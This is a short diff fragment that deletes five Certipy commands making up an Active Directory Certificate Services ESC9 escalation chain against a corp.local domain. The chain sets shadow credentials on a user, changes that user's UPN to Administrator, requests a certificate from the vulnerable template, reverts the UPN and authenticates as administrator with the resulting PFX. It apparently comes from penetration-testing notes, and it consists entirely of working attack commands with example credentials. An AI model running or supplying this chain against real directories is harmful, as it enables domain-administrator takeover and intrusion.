@@ -1,5 +1,0 @@
-certipy shadow auto -username John@corp.local -p Passw0rd -account Jane
-certipy account update -username John@corp.local -password Passw0rd -user Jane -upn Administrator
-certipy req -username jane@corp.local -hashes ... -ca corp-DC-CA -template ESC9
-certipy account update -username John@corp.local -password Passw0rd -user Jane@corp.local
-certipy auth -pfx administrator.pfx -domain corp.local
